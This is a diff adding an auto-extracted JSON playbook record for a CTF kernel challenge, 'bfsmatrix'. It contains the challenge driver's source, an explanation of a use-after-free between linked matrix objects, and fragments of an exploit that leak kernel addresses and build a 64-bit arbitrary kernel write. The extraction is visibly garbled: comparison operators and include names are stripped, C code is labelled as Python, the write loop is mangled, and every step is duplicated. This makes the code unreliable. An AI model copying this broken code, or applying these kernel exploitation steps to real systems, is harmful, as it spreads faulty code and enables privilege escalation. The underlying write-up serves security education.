@@ -1,0 +1,265 @@
+{
+  "id": "nobodyisnobody-write-ups-4d81c09cdcd5",
+  "technique_id": "TECH-CFC0A3551797E832",
+  "name": "bfsmatrix",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Blue Frost Security published a small kernel challenge at OffensiveCon 2023, then make it public for everyone to give it a try: https://twitter.com/bluefrostsec/status/1665999954433720321?s=20 It was a small and easy kernel challenge, and here is a write-up for it:",
+  "concept": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); like you can see in the picture above each matrix is allocated in the kmalloc-64 slub cache, and the data, that is initialized as 64x64 size, is allocated in the Kmalloc-4k cache. second step is to link",
+  "objective": "Reproduce the documented solution for bfsmatrix and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1 - Challenge Overview",
+    "1 - Challenge Overview (command 2)",
+    "2 - The vulnerability",
+    "2 - The vulnerability (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Blue.Frost.Security.challenges/bfsmatrix/README.md",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "Blue.Frost.Security.challenges/bfsmatrix/README.md",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:00:26.026970+00:00",
+    "content_sha256": "fab86aca1905d569618cede60539693ff3edb07d8317e63fc49da5072349173f",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ec6ea6dd169989ce3b117ef8516681510eeff58c8b7823f30cf2ad34e4d5ed80",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 3,
+      "failures": [
+        {
+          "step": 4,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax. Maybe you meant '==' or ':=' instead of '='? (<step-4>, line 1)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Blue.Frost.Security.challenges/bfsmatrix/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/Blue.Frost.Security.challenges/bfsmatrix/README.md"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:00:26.027027+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "bfsmatrix",
+      "general",
+      "Unknown"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-challenge-overview",
+      "phase": "analysis",
+      "title": "1 - Challenge Overview",
+      "action": "The challenge is a device driver running on kernel 6.0.15. The driver source code is provided, and the kernel and module with debug symbols are provided too. so... in the driver you can create a matrix structure which is addressable by a filedescriptor, the matrix structure look like this: the rows and cols values are initialized to 64 by 64, and a chunk of (64 * 64 --> 4096 bytes) is allocated by default for each matrix. the task pointer is initialized to point on current user task structure. y",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n\n#define MAX_MATRIX_NAME 16\n#define DEF_MATRIX_ROWS 64\n#define DEF_MATRIX_COLS 64\n#define MAX_MATRIX_ROWS 1000\n#define MAX_MATRIX_COLS 1000\n#define DEF_MATRIX_NAME \"default_matrix\"\n\nstruct matrix\n{\n  int rows;                 // number of rows in the matrix\n  int cols;                 // number of columns in the matrix\n  uint8_t* data;            // 1-d backing data (rows x cols size)\n  char name[MAX_MATRIX_NAME]; // name of the matrix\n  struct matrix* link;      // linked peer\n  struct task_struct* task; // owner of the object\n  spinlock_t lock;          // fine grained locking\n};\n\nstruct matrix_info\n{\n  int rows;\n  int cols;\n};\n\nstruct matrix_pos\n{\n  int row;\n  int col;\n  uint8_t byte;\n};\n\n#define IOCTL_MATRIX_SET_NAME _IOWR('s', 1, void*)\n#define IOCTL_MATRIX_GET_NAME _IOWR('s', 2, void*)\n#define IOCTL_MATRIX_GET_INFO _IOWR('s', 3, struct matrix_info)\n#define IOCTL_MATRIX_SET_INFO _IOWR('s', 4, struct matrix_info)\n#define IOCTL_MATRIX_GET_POS  _IOWR('s', 5, struct matrix_pos)\n#define IOCTL_MATRIX_SET_POS  _IOWR('s', 6, struct matrix_pos)\n#define IOCTL_MATRIX_DO_LINK  _IOWR('s', 7, int)\n\nstatic int matrix_open(struct inode* inode, struct file* file);\nstatic int matrix_release(struct inode* inode, struct file* file);\nstatic int matrix_do_link(struct matrix* matrix, int ufd);\n\nstatic void reset_matrix_locked(struct matrix* matrix)\n{\n  if (matrix)\n  {\n    matrix->rows = 0;\n    matrix->cols = 0;\n    if (matrix->link)\n      matrix->link->link = NULL;\n  }\n}\n\nstatic int bfs_matrix_pos(\n  struct matrix* matrix,\n  struct matrix_pos __user* upos,\n  int write)\n{\n  uint8_t* byte = NULL;\n  struct matrix* target = NULL;\n\n  struct matrix_pos kpos = {0};\n  if (copy_from_user(&kpos, upos, sizeof(struct matrix_pos)))\n    return -EFAULT;\n\n  spin_lock(&matrix->lock);\n\n  // if write mode, then we use the link\n  if (write)\n  {\n    if (matrix->link)\n    {\n      target = matrix->link;\n      spin_lock(&target->lock);\n    }\n\n    spin_unlock(&matrix->lock);\n  }\n  else\n  {\n    target = matrix;\n  }\n\n  // if we try to write to a matrix without a link then bail out\n  if (! target)\n    return -EINVAL;\n\n  // check the given row is in bounds\n  if (kpos.row = target->rows)\n    goto err;\n\n  // check the given column is in bounds\n  if (kpos.col = target->cols)\n    goto err;\n\n  /* access the matrix in column major order\n   *\n   *     [ 1 2 3 ]\n   * A = [ 4 5 6 ]\n   *     [ 7 8 9 ]\n   *\n   * 1-D (column-major) A (rows=3, cols=3)= [ 1 4 7 2 5 8 3 6 9]\n   * min_row=0 max_row=2, min_col=0, max_col=2\n   * row=0,col=0 A[0][0] = (0 * 3) + 0 = A[0] = 1\n   * row=1,col=2 A[1][2] = (2 * 3) + 1 = A[7] = 6\n   * row=2,col=2 A[2][2] = (2 * 3) + 2 = A[8] = 9\n   */\n\n  byte = &target->data[kpos.col * target->cols + kpos.row];\n\n  if (write)\n    *byte = kpos.byte;\n  else\n    kpos.byte = *byte;\n\n  spin_unlock(&target->lock);\n\n  if (copy_to_user(upos, &kpos, sizeof(struct matrix_pos)))\n    return -EFAULT;\n\n  return 0;\n\nerr:\n  spin_unlock(&target->lock);\n  return -EINVAL;\n}\n\nstatic int matrix_get_info(struct matrix* matrix, struct matrix_info __user* info)\n{\n  struct matrix_info kinfo = { 0 };\n  kinfo.rows = matrix->rows;\n  kinfo.cols = matrix->cols;\n  if (copy_to_user(info, &kinfo, sizeof(struct matrix_info)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic int matrix_set_info(struct matrix* matrix, struct matrix_info __user* info)\n{\n  struct matrix_info kinfo = {0};\n  if (copy_from_user(&kinfo, info, sizeof(struct matrix_info)))\n    return -EFAULT;\n\n  if (kinfo.rows  MAX_MATRIX_ROWS)\n    return -EINVAL;\n\n  if (kinfo.cols  MAX_MATRIX_COLS)\n    return -EINVAL;\n\n  spin_lock(&matrix->lock);\n\n  matrix->rows = kinfo.rows;\n  matrix->cols = kinfo.cols;\n\n  if (matrix->data)\n    kfree(matrix->data);\n\n  matrix->data = kmalloc(matrix->rows * matrix->cols, GFP_KERNEL);\n  if (! matrix->data)\n  {\n    reset_matrix_locked(matrix);\n    spin_unlock(&matrix->lock);\n    return -ENOMEM;\n  }\n\n  spin_unlock(&matrix->lock);\n\n  return 0;\n}\n\nstatic int matrix_set_name(struct matrix* matrix, char __user* name)\n{\n  if (copy_from_user(matrix->name, name, sizeof(matrix->name)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic int matrix_get_name(struct matrix* matrix, char __user* name)\n{\n  if (copy_to_user(name, matrix->name, sizeof(matrix->name)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic long matrix_ioctl(\n  struct file* file,\n  unsigned int code,\n  unsigned long arg)\n{\n  struct matrix* matrix = file->private_data;\n\n  switch (code)\n  {\n    case IOCTL_MATRIX_SET_NAME:\n      return matrix_set_name(matrix, (char __user*) arg);\n    case IOCTL_MATRIX_GET_NAME:\n      return matrix_get_name(matrix, (char __user*) arg);\n    case IOCTL_MATRIX_SET_INFO:\n      return matrix_set_info(matrix, (struct matrix_info __user*) arg);\n    case IOCTL_MATRIX",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "2 - The vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-challenge-overview-command-2",
+      "phase": "analysis",
+      "title": "1 - Challenge Overview (command 2)",
+      "action": "The challenge is a device driver running on kernel 6.0.15. The driver source code is provided, and the kernel and module with debug symbols are provided too. so... in the driver you can create a matrix structure which is addressable by a filedescriptor, the matrix structure look like this: the rows and cols values are initialized to 64 by 64, and a chunk of (64 * 64 --> 4096 bytes) is allocated by default for each matrix. the task pointer is initialized to point on current user task structure. y",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "struct matrix\n{\n  int rows;                 // number of rows in the matrix\n  int cols;                 // number of columns in the matrix\n  uint8_t* data;            // 1-d backing data (rows x cols size)\n  char name[MAX_MATRIX_NAME]; // name of the matrix\n  struct matrix* link;      // linked peer\n  struct task_struct* task; // owner of the object\n  spinlock_t lock;          // fine grained locking\n};",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "2 - The vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability",
+      "phase": "analysis",
+      "title": "2 - The vulnerability",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "close(fd2);",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability-command-2",
+      "phase": "analysis",
+      "title": "2 - The vulnerability (command 2)",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "for (i=0, task_struct=0; i<8; i++)\n\t\ttask_struct |= (uint64_t)matrix_get_pos(fd5,i,5)<<(i<<3);\n\tprintf(\"task_struct = 0x%llx\\n\", task_struct);\n\n\t// calculate address of fd3\n\tfor (i=0, fd3_addr=0; i<8; i++)\n\t\tfd3_addr |= (uint64_t)matrix_get_pos(fd5,i,4)<<(i<<3);\n\tfd3_addr -= 0xc0;\n\tprintf(\"fd3_addr = 0x%llx\\n\", fd3_addr);",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability-command-3",
+      "phase": "analysis",
+      "title": "2 - The vulnerability (command 3)",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void kwrite64(uint64_t addr, uint64_t value)\n{\nint i;\n\t// set data ptr in fd2\n\tfor (i=0; i>(i>(i<<3))&0xff );\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-challenge-overview",
+      "phase": "analysis",
+      "title": "1 - Challenge Overview",
+      "action": "The challenge is a device driver running on kernel 6.0.15. The driver source code is provided, and the kernel and module with debug symbols are provided too. so... in the driver you can create a matrix structure which is addressable by a filedescriptor, the matrix structure look like this: the rows and cols values are initialized to 64 by 64, and a chunk of (64 * 64 --> 4096 bytes) is allocated by default for each matrix. the task pointer is initialized to point on current user task structure. y",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n\n#define MAX_MATRIX_NAME 16\n#define DEF_MATRIX_ROWS 64\n#define DEF_MATRIX_COLS 64\n#define MAX_MATRIX_ROWS 1000\n#define MAX_MATRIX_COLS 1000\n#define DEF_MATRIX_NAME \"default_matrix\"\n\nstruct matrix\n{\n  int rows;                 // number of rows in the matrix\n  int cols;                 // number of columns in the matrix\n  uint8_t* data;            // 1-d backing data (rows x cols size)\n  char name[MAX_MATRIX_NAME]; // name of the matrix\n  struct matrix* link;      // linked peer\n  struct task_struct* task; // owner of the object\n  spinlock_t lock;          // fine grained locking\n};\n\nstruct matrix_info\n{\n  int rows;\n  int cols;\n};\n\nstruct matrix_pos\n{\n  int row;\n  int col;\n  uint8_t byte;\n};\n\n#define IOCTL_MATRIX_SET_NAME _IOWR('s', 1, void*)\n#define IOCTL_MATRIX_GET_NAME _IOWR('s', 2, void*)\n#define IOCTL_MATRIX_GET_INFO _IOWR('s', 3, struct matrix_info)\n#define IOCTL_MATRIX_SET_INFO _IOWR('s', 4, struct matrix_info)\n#define IOCTL_MATRIX_GET_POS  _IOWR('s', 5, struct matrix_pos)\n#define IOCTL_MATRIX_SET_POS  _IOWR('s', 6, struct matrix_pos)\n#define IOCTL_MATRIX_DO_LINK  _IOWR('s', 7, int)\n\nstatic int matrix_open(struct inode* inode, struct file* file);\nstatic int matrix_release(struct inode* inode, struct file* file);\nstatic int matrix_do_link(struct matrix* matrix, int ufd);\n\nstatic void reset_matrix_locked(struct matrix* matrix)\n{\n  if (matrix)\n  {\n    matrix->rows = 0;\n    matrix->cols = 0;\n    if (matrix->link)\n      matrix->link->link = NULL;\n  }\n}\n\nstatic int bfs_matrix_pos(\n  struct matrix* matrix,\n  struct matrix_pos __user* upos,\n  int write)\n{\n  uint8_t* byte = NULL;\n  struct matrix* target = NULL;\n\n  struct matrix_pos kpos = {0};\n  if (copy_from_user(&kpos, upos, sizeof(struct matrix_pos)))\n    return -EFAULT;\n\n  spin_lock(&matrix->lock);\n\n  // if write mode, then we use the link\n  if (write)\n  {\n    if (matrix->link)\n    {\n      target = matrix->link;\n      spin_lock(&target->lock);\n    }\n\n    spin_unlock(&matrix->lock);\n  }\n  else\n  {\n    target = matrix;\n  }\n\n  // if we try to write to a matrix without a link then bail out\n  if (! target)\n    return -EINVAL;\n\n  // check the given row is in bounds\n  if (kpos.row = target->rows)\n    goto err;\n\n  // check the given column is in bounds\n  if (kpos.col = target->cols)\n    goto err;\n\n  /* access the matrix in column major order\n   *\n   *     [ 1 2 3 ]\n   * A = [ 4 5 6 ]\n   *     [ 7 8 9 ]\n   *\n   * 1-D (column-major) A (rows=3, cols=3)= [ 1 4 7 2 5 8 3 6 9]\n   * min_row=0 max_row=2, min_col=0, max_col=2\n   * row=0,col=0 A[0][0] = (0 * 3) + 0 = A[0] = 1\n   * row=1,col=2 A[1][2] = (2 * 3) + 1 = A[7] = 6\n   * row=2,col=2 A[2][2] = (2 * 3) + 2 = A[8] = 9\n   */\n\n  byte = &target->data[kpos.col * target->cols + kpos.row];\n\n  if (write)\n    *byte = kpos.byte;\n  else\n    kpos.byte = *byte;\n\n  spin_unlock(&target->lock);\n\n  if (copy_to_user(upos, &kpos, sizeof(struct matrix_pos)))\n    return -EFAULT;\n\n  return 0;\n\nerr:\n  spin_unlock(&target->lock);\n  return -EINVAL;\n}\n\nstatic int matrix_get_info(struct matrix* matrix, struct matrix_info __user* info)\n{\n  struct matrix_info kinfo = { 0 };\n  kinfo.rows = matrix->rows;\n  kinfo.cols = matrix->cols;\n  if (copy_to_user(info, &kinfo, sizeof(struct matrix_info)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic int matrix_set_info(struct matrix* matrix, struct matrix_info __user* info)\n{\n  struct matrix_info kinfo = {0};\n  if (copy_from_user(&kinfo, info, sizeof(struct matrix_info)))\n    return -EFAULT;\n\n  if (kinfo.rows  MAX_MATRIX_ROWS)\n    return -EINVAL;\n\n  if (kinfo.cols  MAX_MATRIX_COLS)\n    return -EINVAL;\n\n  spin_lock(&matrix->lock);\n\n  matrix->rows = kinfo.rows;\n  matrix->cols = kinfo.cols;\n\n  if (matrix->data)\n    kfree(matrix->data);\n\n  matrix->data = kmalloc(matrix->rows * matrix->cols, GFP_KERNEL);\n  if (! matrix->data)\n  {\n    reset_matrix_locked(matrix);\n    spin_unlock(&matrix->lock);\n    return -ENOMEM;\n  }\n\n  spin_unlock(&matrix->lock);\n\n  return 0;\n}\n\nstatic int matrix_set_name(struct matrix* matrix, char __user* name)\n{\n  if (copy_from_user(matrix->name, name, sizeof(matrix->name)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic int matrix_get_name(struct matrix* matrix, char __user* name)\n{\n  if (copy_to_user(name, matrix->name, sizeof(matrix->name)))\n    return -EFAULT;\n  return 0;\n}\n\nstatic long matrix_ioctl(\n  struct file* file,\n  unsigned int code,\n  unsigned long arg)\n{\n  struct matrix* matrix = file->private_data;\n\n  switch (code)\n  {\n    case IOCTL_MATRIX_SET_NAME:\n      return matrix_set_name(matrix, (char __user*) arg);\n    case IOCTL_MATRIX_GET_NAME:\n      return matrix_get_name(matrix, (char __user*) arg);\n    case IOCTL_MATRIX_SET_INFO:\n      return matrix_set_info(matrix, (struct matrix_info __user*) arg);\n    case IOCTL_MATRIX",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "2 - The vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-challenge-overview-command-2",
+      "phase": "analysis",
+      "title": "1 - Challenge Overview (command 2)",
+      "action": "The challenge is a device driver running on kernel 6.0.15. The driver source code is provided, and the kernel and module with debug symbols are provided too. so... in the driver you can create a matrix structure which is addressable by a filedescriptor, the matrix structure look like this: the rows and cols values are initialized to 64 by 64, and a chunk of (64 * 64 --> 4096 bytes) is allocated by default for each matrix. the task pointer is initialized to point on current user task structure. y",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "struct matrix\n{\n  int rows;                 // number of rows in the matrix\n  int cols;                 // number of columns in the matrix\n  uint8_t* data;            // 1-d backing data (rows x cols size)\n  char name[MAX_MATRIX_NAME]; // name of the matrix\n  struct matrix* link;      // linked peer\n  struct task_struct* task; // owner of the object\n  spinlock_t lock;          // fine grained locking\n};",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "2 - The vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability",
+      "phase": "analysis",
+      "title": "2 - The vulnerability",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "close(fd2);",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability-command-2",
+      "phase": "analysis",
+      "title": "2 - The vulnerability (command 2)",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "for (i=0, task_struct=0; i<8; i++)\n\t\ttask_struct |= (uint64_t)matrix_get_pos(fd5,i,5)<<(i<<3);\n\tprintf(\"task_struct = 0x%llx\\n\", task_struct);\n\n\t// calculate address of fd3\n\tfor (i=0, fd3_addr=0; i<8; i++)\n\t\tfd3_addr |= (uint64_t)matrix_get_pos(fd5,i,4)<<(i<<3);\n\tfd3_addr -= 0xc0;\n\tprintf(\"fd3_addr = 0x%llx\\n\", fd3_addr);",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-the-vulnerability-command-3",
+      "phase": "analysis",
+      "title": "2 - The vulnerability (command 3)",
+      "action": "There is an UAF vulnerability, when you linked many matrix together, if you release one of them in between, the previous linked matrix still has a pointer to it. So trying to write a byte to the previous linked matrix, will write in the just freed matrix.. that's the vulnerability we will exploit. So here is the plan: first we will allocate five matrix named fd1,fd2,fd3,fd4 and fd5, like this: fd1 = matrix_new(); fd2 = matrix_new(); fd3 = matrix_new(); fd4 = matrix_new(); fd5 = matrix_new(); lik",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void kwrite64(uint64_t addr, uint64_t value)\n{\nint i;\n\t// set data ptr in fd2\n\tfor (i=0; i>(i>(i<<3))&0xff );\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:00:26.471185+00:00",
+  "updated_at": "2026-11-26T14:00:26.471208+00:00"
+}
